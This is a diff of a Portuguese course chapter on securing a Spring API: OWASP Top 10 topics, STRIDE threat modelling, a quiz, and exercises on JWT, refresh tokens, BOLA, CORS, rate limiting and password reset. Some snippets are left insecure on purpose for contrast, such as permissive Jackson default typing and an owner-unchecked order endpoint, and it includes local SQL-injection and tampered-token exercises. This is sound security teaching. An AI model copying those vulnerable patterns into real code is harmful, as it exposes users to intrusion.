+```java title="src/main/java/br/com/loja/config/JacksonSeguro.java"
+// ❌ permite ao atacante escolher a classe instanciada
 mapper.activateDefaultTyping(LaissezFaireSubTypeValidator.instance, DefaultTyping.NON_FINAL);
+```
 
-// SEGURO: tipos fechados e declarados
+```java title="src/main/java/br/com/loja/pagamento/PagamentoRequest.java"
+// ✅ tipos fechados e declarados
 @JsonTypeInfo(use = JsonTypeInfo.Id.NAME, property = "tipo")
 @JsonSubTypes({
-    @JsonSubTypes.Type(value = PagamentoPix.class,    name = "PIX"),
-    @JsonSubTypes.Type(value = PagamentoCartao.class, name = "CARTAO")
+    @JsonSubTypes.Type(value = PagamentoPixRequest.class,    name = "PIX"),
+    @JsonSubTypes.Type(value = PagamentoCartaoRequest.class, name = "CARTAO")
 })
-sealed interface PagamentoRequest permits PagamentoPix, PagamentoCartao {}
+public sealed interface PagamentoRequest permits PagamentoPixRequest, PagamentoCartaoRequest {}
 ```
 
 Nunca use `ObjectInputStream` com dados vindos de fora.
 
-#### Verificando dependências e imagem
+### 6. Misconfiguração
 
-```bash
-./mvnw org.owasp:dependency-check-maven:check          # relatório em target/dependency-check-report.html
+| Problema | Correção |
+| --- | --- |
+| Console H2, Swagger, Actuator abertos | Desligar ou proteger; perfis por ambiente |
+| `ddl-auto=update` em produção | Migrations; `validate` |
+| Credenciais padrão (`admin/admin`) | Remover, forçar troca |
+| Stack trace visível | `server.error.include-*=never` |
+| Portas de banco expostas à internet | Rede privada, firewall |
+
+### 7. Componentes vulneráveis
+
+```bash title="terminal"
+./mvnw org.owasp:dependency-check-maven:check     # relatório em target/
 ./mvnw versions:display-dependency-updates
-trivy image loja:1.0                                   # vulnerabilidades da imagem Docker
-docker scout cves loja:1.0
+trivy image loja:1.0                              # vulnerabilidades da imagem
 ```
 
-```yaml
-# .github/dependabot.yml
+```yaml title=".github/dependabot.yml"
 version: 2
 updates:
   - package-ecosystem: maven
     directory: "/"
     schedule: { interval: weekly }
-    open-pull-requests-limit: 5
   - package-ecosystem: docker
     directory: "/"
     schedule: { interval: weekly }
 ```
 
-#### Praticando com aplicações vulneráveis
+O caso **Log4Shell** (2021) deixou a lição: dependência é superfície de ataque, e atualizar é parte da segurança.
 
-```bash
-docker run --rm -p 3000:3000 bkimminich/juice-shop          # OWASP Juice Shop
-docker run --rm -p 8080:8080 webgoat/webgoat                # OWASP WebGoat (Java/Spring)
+### Modelagem de ameaças com STRIDE
+
+| Letra | Ameaça | Pergunta | No nosso login |
+| --- | --- | --- | --- |
+| **S** | *Spoofing* | Como alguém finge ser outro? | BCrypt, MFA, token assinado |
+| **T** | *Tampering* | O que pode ser alterado? | Assinatura verificada, algoritmo fixo |
+| **R** | *Repudiation* | Temos prova de quem fez? | Auditoria com autor e horário |
+| **I** | *Information disclosure* | O que pode vazar? | Mensagens uniformes, erros sem detalhe |
+| **D** | *Denial of service* | O que derruba? | Rate limit, timeouts, limites de tamanho |
+| **E** | *Elevation of privilege* | Como ganhar mais poder? | DTO fechado, papel no servidor |
+
+### Para praticar
+
+```bash title="terminal — somente em ambiente seu"
+docker run --rm -p 3000:3000 bkimminich/juice-shop      # OWASP Juice Shop
+docker run --rm -p 8080:8080 webgoat/webgoat            # OWASP WebGoat (Java/Spring)
 docker run --rm -t ghcr.io/zaproxy/zaproxy zap-baseline.py -t http://host.docker.internal:8080
 ```
 
-Use **somente** em ambientes seus. Testar sistemas de terceiros sem autorização é crime.
+:::aviso Só em ambientes seus
+Testar sistemas de terceiros sem autorização é crime. Juice Shop e WebGoat existem justamente para dar um alvo legítimo.
+:::
 
-#### STRIDE aplicado ao login desta fase
-
-| Ameaça | No fluxo de login | Defesa adotada |
-| --- | --- | --- |
-| **S**poofing | Fingir ser outro usuário | Senha com BCrypt, MFA, token assinado |
-| **T**ampering | Alterar o papel dentro do JWT | Assinatura verificada; algoritmo fixo |
-| **R**epudiation | "Não fui eu que cancelei" | Log de auditoria com autor, ação e horário |
-| **I**nformation disclosure | Descobrir quem tem conta | Mensagens uniformes; erros sem detalhe |
-| **D**enial of service | Força bruta e flood no login | Rate limit, atraso progressivo, timeouts |
-| **E**levation of privilege | Virar admin pelo cadastro | DTO fechado; papel definido no servidor |
-
-#### Revisão final, em forma de perguntas
+### Revisão final, em perguntas
 
 ```text
 1. Toda rota que altera estado exige autenticação E autorização?
-2. Todo acesso a um objeto por id verifica o DONO, não só o papel?
+2. Todo acesso por id verifica o DONO, não só o papel?
 3. Alguma consulta concatena string vinda do usuário?
 4. Algum erro devolve stack trace, SQL ou nome de classe?
 5. Existe limite de tentativas no login e nas rotas caras?
@@ -4220,22 +3532,43 @@ Use **somente** em ambientes seus. Testar sistemas de terceiros sem autorizaçã
 8. Existe teste automatizado que PROVA cada negativa (401, 403, 404)?
 ```
 
----
+:::mapa Mapa mental
+As listas da OWASP são **checklist de revisão**, não leitura única.
+Injeção se resolve com parâmetros; o que não é parametrizável vira *allowlist*.
+Entrada é hostil até prova em contrário: tipo real do arquivo, host permitido, tipo declarado na desserialização.
+Dependência desatualizada é vulnerabilidade conhecida esperando ser usada.
+STRIDE transforma "será que é seguro?" em seis perguntas respondíveis.
+:::
 
-### Erros comuns
+```quiz
+P: Parâmetros em consultas resolvem injeção de SQL em todos os casos?
++ Não: nome de coluna e direção de ordenação não são parametrizáveis e exigem *allowlist*
+- Sim, sempre
+- Só em consultas JPQL
+- Só quando se usa `JdbcClient`
+> `order by ` + entrada do usuário é um vetor clássico que o `PreparedStatement` não cobre.
 
-- Tratar segurança como "fase final" em vez de requisito desde o desenho.
-- Corrigir o sintoma (esconder um botão) e não a causa (falta de autorização no servidor).
-- Confiar em ofuscação (`/api/segredo-123`) como proteção.
-- Nunca atualizar dependências.
-- Implementar criptografia ou autenticação **caseira**.
+P: Qual é a defesa principal contra SSRF?
++ Lista de hosts permitidos e bloqueio de endereços internos depois de resolver o DNS
+- Validar apenas o esquema da URL
+- Usar timeout curto
+- Bloquear requisições POST
+> Validar só o texto da URL não impede um host que resolve para `169.254.169.254`.
 
-### Exercícios
+P: Por que validar o tipo real do arquivo enviado, e não a extensão?
++ Porque a extensão é parte do nome e pode ser trocada à vontade pelo cliente
+- Porque extensões não existem em `multipart`
+- Porque o Spring remove a extensão
+- Porque o navegador não envia o nome
+> O mesmo vale para o `Content-Type` declarado: ele vem do cliente.
 
-1. Suba o **Juice Shop** (`docker run -p 3000:3000 bkimminich/juice-shop`) e explore ao menos uma falha de injeção e uma de controle de acesso.
-2. Escreva uma consulta vulnerável a SQL injection (em ambiente de estudo), explore-a e corrija com parâmetros.
-3. Rode o **OWASP Dependency-Check** no seu projeto e analise o relatório.
-4. Faça um STRIDE de uma página: login → emissão de JWT → chamada à API.
+P: Qual é o propósito do STRIDE?
++ Transformar "será que é seguro?" em seis perguntas concretas sobre um fluxo
+- Classificar vulnerabilidades por gravidade
+- Substituir testes de segurança
+- Medir a cobertura de testes
+> É uma técnica de modelagem de ameaças, aplicada sobre o desenho antes de o código existir.
+```
 
 ---
 
@@ -4260,7 +3593,7 @@ Doze exercícios **resolvidos**, construindo uma API de autenticação peça por
 #### 1.1 O que muda ao adicionar o starter
 
 **Objetivo:** ver o padrão seguro do Boot antes de configurar qualquer coisa.
-**Usa:** tópico 1.
+**Usa:** aula 1.
 
 ```xml
 <dependency>
@@ -4328,7 +3661,7 @@ Liste, a partir do log, os filtros que a sua requisição atravessou e em que or
 #### 1.2 Senhas: o certo e o errado, lado a lado
 
 **Objetivo:** sentir na prática por que hash rápido não serve.
-**Usa:** tópico 3.
+**Usa:** aula 4.
 
 ```java
 package br.com.loja.pratica.seguranca;
@@ -4375,7 +3708,7 @@ class ComparacaoDeHash implements CommandLineRunner {
 #### 1.3 Papéis e os códigos 401 e 403
 
 **Objetivo:** distinguir "não sei quem é você" de "sei, mas você não pode".
-**Usa:** tópicos 2 e 7.
+**Usa:** aulas 2 e 11.
 
 ```java
 @Bean
@@ -4421,7 +3754,7 @@ curl -i -u root:senha-de-teste-2 localhost:8080/api/admin/usuarios # 200
 #### 2.1 Usuários de verdade, no banco
 
 **Objetivo:** substituir os usuários em memória pelo banco da Fase 5.
-**Usa:** tópicos 2 e 3.
+**Usa:** aulas 3 e 4.
 
 ```sql
 -- V10__usuarios.sql
@@ -4515,7 +3848,7 @@ select email, left(senha_hash, 7) as prefixo, length(senha_hash) from usuario;
 #### 2.2 Emitindo e validando JWT
 
 **Objetivo:** login que devolve token, e API que o valida sem sessão.
-**Usa:** tópico 4.
+**Usa:** aulas 5 e 6.
 
 ```xml
 <dependency>
@@ -4639,7 +3972,7 @@ curl -i -H "Authorization: Bearer $TOKEN.adulterado" localhost:8080/api/eu   # 4
 #### 2.3 Erros padronizados na cadeia de filtros
 
 **Objetivo:** 401 e 403 saírem no mesmo formato dos erros do controller.
-**Usa:** tópicos 1 e 2.
+**Usa:** aulas 1 e 2.
 
 ```java
 http.exceptionHandling(e -> e
@@ -4690,7 +4023,7 @@ E compare: o login com e-mail inexistente e o login com senha errada devem produ
 #### 3.1 Refresh token com rotação
 
 **Objetivo:** sessão longa sem token longo, e detecção de roubo.
-**Usa:** tópico 4.
+**Usa:** aulas 5 e 6.
 
 ```sql
 -- V11__refresh_token.sql
@@ -4772,7 +4105,7 @@ select left(token_hash, 10) as hash, usado, familia from refresh_token order by 
 #### 3.2 BOLA: o ataque de trocar o número
 
 **Objetivo:** reproduzir a falha nº 1 em APIs e corrigi-la de duas formas.
-**Usa:** tópico 8.
+**Usa:** aula 12.
 
 ```java
 // VULNERÁVEL: autentica, mas não confere o dono
@@ -4833,7 +4166,7 @@ curl -i -H "Authorization: Bearer $TOKEN_ANA" localhost:8080/api/pedidos/1    # 
 #### 3.3 CORS para o front local, sem abrir tudo
 
 **Objetivo:** fazer um front em outra porta funcionar, entendendo o preflight.
-**Usa:** tópico 9.
+**Usa:** aula 13.
 
 ```bash
 mkdir -p /tmp/front && cat > /tmp/front/index.html <<'HTML'
@@ -4906,7 +4239,7 @@ A última linha é a lição do exercício.
 #### 4.1 Rate limit no login
 
 **Objetivo:** tornar força bruta inviável sem trancar o usuário legítimo.
-**Usa:** tópico 10.
+**Usa:** aula 15.
 
 ```java
 @Component
@@ -4996,7 +4329,7 @@ redis-cli KEYS 'rl:*'      # veja a chave e o TTL
 #### 4.2 Recuperação de senha que não vaza nada
 
 **Objetivo:** o fluxo mais delicado da autenticação, feito direito.
-**Usa:** tópicos 3, 4 e 10.
+**Usa:** aulas 4, 7 e 15.
 
 ```sql
 -- V12__reset_senha.sql
@@ -5086,7 +4419,7 @@ curl -i -H "Authorization: Bearer $TOKEN_ANTIGO" localhost:8080/api/eu          
 #### 5.1 Endureça a API e prove com testes
 
 **Objetivo:** fechar a fase. Sem solução: só critérios e pontos de partida.
-**Usa:** tópicos 7 a 11.
+**Usa:** aulas 11 a 16.
 
 **O que construir sobre o que você já tem:**
 
